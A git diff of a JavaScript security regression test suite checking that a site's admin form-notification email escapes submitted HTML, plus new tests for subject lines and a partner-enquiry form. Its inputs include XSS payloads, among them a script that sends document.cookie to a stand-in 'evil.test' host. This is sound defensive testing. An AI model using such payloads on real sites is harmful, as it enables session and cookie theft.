@@ -1,11 +1,15 @@
 // Security regression coverage: HTML injection fix in the admin
-// form-submission notification email (forms.controller.js). Two layers:
+// form-submission notification email. Two layers:
 //
-// 1. buildNotificationEmailHtml() tested directly with realistic malicious
-//    payloads -- this is the exact function submitFormHandler calls to
-//    build the email body, not a reimplementation of it, so this is already
-//    "the actual email HTML generation path," not just the escaping helper
-//    in isolation (htmlEscape.test.js covers that separately).
+// 1. buildFormNotificationEmail() (MAIL-01/02/03's professional template,
+//    Backend/src/services/emailTemplates/formNotification.js) tested
+//    directly with realistic malicious payloads -- this is the exact
+//    function submitFormHandler calls to build the email body, not a
+//    reimplementation of it. Pre-MAIL-01, this dumped raw escaped JSON
+//    (`<pre>...</pre>`); these tests were updated to match the new
+//    professional HTML structure while preserving the exact security
+//    property under test -- escaping, no raw markup, Unicode preservation,
+//    and non-mutation of the caller's values object.
 // 2. submitFormHandler exercised end to end via the real Express app
 //    (createApp()) against a throwaway in-memory MongoDB (mongodb-memory-
 //    server, same pattern as blogPost.model.minimize.test.js and the auth
@@ -21,14 +25,14 @@ import { MongoMemoryServer } from 'mongodb-memory-server';
 import mongoose from 'mongoose';
 
 let mem;
-let buildNotificationEmailHtml;
+let buildFormNotificationEmail;
 let FormSubmissionModel;
 let app;
 
 before(async () => {
   mem = await MongoMemoryServer.create();
   await mongoose.connect(mem.getUri());
-  ({ buildNotificationEmailHtml } = await import('./forms.controller.js'));
+  ({ buildFormNotificationEmail } = await import('../../services/emailTemplates/formNotification.js'));
   ({ FormSubmissionModel } = await import('./formSubmission.model.js'));
   const { createApp } = await import('../../app.js');
   app = createApp();
@@ -39,58 +43,115 @@ after(async () => {
   await mem.stop();
 });
 
-// --- buildNotificationEmailHtml: the actual email-generation code path ---
+// --- buildFormNotificationEmail: the actual email-generation code path ---
 
-test('normal submitted text renders correctly in the email body', () => {
-  const html = buildNotificationEmailHtml({ name: 'Jane Doe', email: 'jane@example.test', message: 'Hello, I have a question.' });
+test('normal submitted text renders correctly in the email body (HTML and plain-text)', () => {
+  const { html, text } = buildFormNotificationEmail('contact', { name: 'Jane Doe', email: 'jane@example.test', message: 'Hello, I have a question.' });
   assert.match(html, /Jane Doe/);
   assert.match(html, /Hello, I have a question\./);
+  assert.match(text, /Jane Doe/);
+  assert.match(text, /Hello, I have a question\./);
+});
+
+test('no raw JSON is ever rendered (MAIL-01)', () => {
+  const { html } = buildFormNotificationEmail('contact', { name: 'Jane Doe', email: 'jane@example.test', message: 'Hi' });
+  assert.doesNotMatch(html, /<pre>/);
+  assert.doesNotMatch(html, /\{\s*"name"/);
 });
 
 test('an HTML tag in a submitted field is escaped, not rendered as markup', () => {
-  const html = buildNotificationEmailHtml({ name: 'A', message: '<b>bold claim</b>' });
+  const { html } = buildFormNotificationEmail('contact', { name: 'A', email: 'a@example.test', message: '<b>bold claim</b>' });
   assert.doesNotMatch(html, /<b>bold claim<\/b>/);
   assert.match(html, /&lt;b&gt;bold claim&lt;\/b&gt;/);
 });
 
 test('script-like markup in a submitted field is displayed as inert text', () => {
-  const html = buildNotificationEmailHtml({ message: '<script>fetch("https://evil.test/steal?c="+document.cookie)</script>' });
+  const { html } = buildFormNotificationEmail('contact', {
+    name: 'A',
+    email: 'a@example.test',
+    message: '<script>fetch("https://evil.test/steal?c="+document.cookie)</script>',
+  });
   assert.doesNotMatch(html, /<script>/);
   assert.match(html, /&lt;script&gt;/);
 });
 
 test('ampersands and quotation marks in submitted fields are escaped', () => {
-  const html = buildNotificationEmailHtml({ organization: 'Smith & Co.', message: `They said "urgent" and it's real` });
+  const { html } = buildFormNotificationEmail('contact', {
+    name: 'A',
+    email: 'a@example.test',
+    organization: 'Smith & Co.',
+    message: `They said "urgent" and it's real`,
+  });
   assert.match(html, /Smith &amp; Co\./);
-  // JSON.stringify backslash-escapes an embedded " before escapeHtml ever
-  // runs (e.g. `"urgent"` -> `\"urgent\"` inside the JSON text), so the
-  // quote character itself still becomes &quot; -- just preceded by the
-  // JSON string's own backslash, which is not an HTML-special character.
-  assert.match(html, /\\&quot;urgent\\&quot;/);
+  assert.match(html, /&quot;urgent&quot;/);
   assert.match(html, /it&#39;s real/);
 });
 
-test('an HTML/script payload nested inside a sub-object is escaped too (not just top-level fields)', () => {
-  const html = buildNotificationEmailHtml({
+test('a multiline message is escaped and rendered with line breaks, not raw newlines or markup', () => {
+  const { html, text } = buildFormNotificationEmail('contact', {
     name: 'A',
-    message: 'see details',
-    extra: { comment: '<img src=x onerror=alert(document.domain)>' },
+    email: 'a@example.test',
+    message: 'Line one\n<script>bad()</script>\nLine three',
   });
-  assert.doesNotMatch(html, /<img src=x onerror=/);
-  assert.match(html, /&lt;img src=x onerror=alert\(document\.domain\)&gt;/);
+  assert.match(html, /Line one<br>/);
+  assert.match(html, /&lt;script&gt;bad\(\)&lt;\/script&gt;<br>/);
+  assert.match(html, /Line three/);
+  assert.match(text, /Line one/);
+  assert.match(text, /Line three/);
 });
 
 test('Unicode and Sanskrit text in submitted fields is preserved exactly, unescaped', () => {
-  const html = buildNotificationEmailHtml({ name: 'योगाचार्य', message: 'Namaste. Interested in the Gītā study group.' });
+  const { html } = buildFormNotificationEmail('contact', { name: 'योगाचार्य', email: 'a@example.test', message: 'Namaste. Interested in the Gītā study group.' });
   assert.match(html, /योगाचार्य/);
   assert.match(html, /Gītā/);
 });
 
-test('building the email HTML does not mutate the original submitted values object', () => {
-  const values = { name: 'A', message: '<script>bad()</script>', nested: { x: 'Tom & Jerry' } };
+test('building the email does not mutate the original submitted values object', () => {
+  const values = { name: 'A', email: 'a@example.test', message: '<script>bad()</script>' };
   const beforeSnapshot = JSON.parse(JSON.stringify(values));
-  buildNotificationEmailHtml(values);
+  buildFormNotificationEmail('contact', values);
   assert.deepEqual(values, beforeSnapshot, 'the values object passed in must be byte-identical afterward');
+});
+
+test('an optional/missing field (e.g. no organization) is simply omitted, not shown as blank or "undefined"', () => {
+  const { html, text } = buildFormNotificationEmail('contact', { name: 'A', email: 'a@example.test', message: 'Hi' });
+  assert.doesNotMatch(html, />undefined</);
+  assert.doesNotMatch(html, />Organization</); // label itself must not appear when the field is absent
+  assert.doesNotMatch(text, /undefined/);
+});
+
+test('every real formKey gets its own distinct, non-generic subject line (MAIL-03)', () => {
+  const contact = buildFormNotificationEmail('contact', { name: 'A', email: 'a@example.test', message: 'hi' });
+  const internship = buildFormNotificationEmail('contact', { name: 'A', email: 'a@example.test', message: 'hi', subject: 'Internships - Content Team' });
+  const volunteer = buildFormNotificationEmail('contact', { name: 'A', email: 'a@example.test', message: 'hi', subject: 'Volunteering' });
+  const csr = buildFormNotificationEmail('csr-enquiry', { name: 'A', email: 'a@example.test', message: 'hi', organisation: 'Org', mobile: '+911234567890' });
+  const newsletter = buildFormNotificationEmail('newsletter', { email: 'a@example.test' });
+
+  assert.equal(contact.subject, 'New Contact Enquiry – Vyoma.org');
+  assert.equal(internship.subject, 'New Internship Application – Vyoma.org');
+  assert.equal(volunteer.subject, 'New Volunteer Application – Vyoma.org');
+  assert.equal(csr.subject, 'New CSR Partnership Enquiry – Vyoma.org');
+  assert.equal(newsletter.subject, 'New Newsletter Subscription – Vyoma.org');
+
+  const subjects = new Set([contact.subject, internship.subject, volunteer.subject, csr.subject, newsletter.subject]);
+  assert.equal(subjects.size, 5, 'every form must have a distinct subject, not the same generic one');
+});
+
+test('an unrecognized formKey still gets a professional (never raw-JSON) fallback template', () => {
+  const { subject, html } = buildFormNotificationEmail('some-future-form', { name: 'A', customField: 'value' });
+  assert.match(subject, /Some Future Form/);
+  assert.doesNotMatch(html, /<pre>/);
+  assert.match(html, /Custom Field/); // prettified label, not the raw camelCase key
+  assert.match(html, />value</);
+});
+
+test('an unrecognized contact subject/reason still falls back to the general enquiry template, never an error', () => {
+  const { subject, heading } = (() => {
+    const r = buildFormNotificationEmail('contact', { name: 'A', email: 'a@example.test', message: 'hi', reason: 'Something brand new' });
+    return { subject: r.subject, heading: r.html };
+  })();
+  assert.equal(subject, 'New Contact Enquiry – Vyoma.org');
+  assert.match(heading, /New contact enquiry/);
 });
 
 // --- submitFormHandler end to end: the fix must not change observable behavior ---
@@ -141,5 +202,47 @@ test('validation behavior (missing required fields) is unchanged by the fix', as
   assert.equal(res.status, 422);
   assert.equal(body.code, 'VALIDATION_ERROR');
   assert.ok(body.fieldErrors.name);
+  assert.ok(body.fieldErrors.message);
+});
+
+// --- Bug 1 investigation (reported: "Contact Form and Partner Enquiry forms
+// are not submitting") -- the 'csr-enquiry' formKey (CSRProjectsBoard.jsx's
+// "Partner Enquiry" form) had never been exercised end to end against the
+// real app before; only 'contact' was. This submits the exact field shape
+// that component actually sends (CSRProjectsBoard.jsx: name, email,
+// organisation, mobile, comment mapped to message, projectOfInterest), to
+// directly rule out (or confirm) a backend-side defect specific to this
+// formKey or its extra, non-'contact' fields. ---
+
+test('a "csr-enquiry" submission, with the exact field shape CSRProjectsBoard.jsx sends, succeeds (201) and stores every field including the extra ones', async () => {
+  const values = {
+    name: 'Partner Org Contact',
+    email: 'partner@example.test',
+    organisation: 'Example Foundation',
+    mobile: '+91 98765 43210',
+    message: 'Interested in partnering on the Experience Center.',
+    projectOfInterest: 'SSS Experience Center – Vyoma HQ',
+  };
+  const { res, body } = await submit('csr-enquiry', values);
+  assert.equal(res.status, 201);
+  assert.ok(body.data.submissionId);
+
+  const stored = await FormSubmissionModel.findById(body.data.submissionId).lean();
+  assert.equal(stored.formKey, 'csr-enquiry');
+  assert.equal(stored.values.organisation, 'Example Foundation');
+  assert.equal(stored.values.mobile, '+91 98765 43210');
+  assert.equal(stored.values.projectOfInterest, 'SSS Experience Center – Vyoma HQ');
+});
+
+test('a "csr-enquiry" submission missing the required message field is rejected with 422, same validation as every other formKey', async () => {
+  const { res, body } = await submit('csr-enquiry', {
+    name: 'Partner Org Contact',
+    email: 'partner@example.test',
+    organisation: 'Example Foundation',
+    mobile: '+91 98765 43210',
+    projectOfInterest: 'SSS Experience Center – Vyoma HQ',
+  });
+  assert.equal(res.status, 422);
+  assert.equal(body.code, 'VALIDATION_ERROR');
   assert.ok(body.fieldErrors.message);
 });
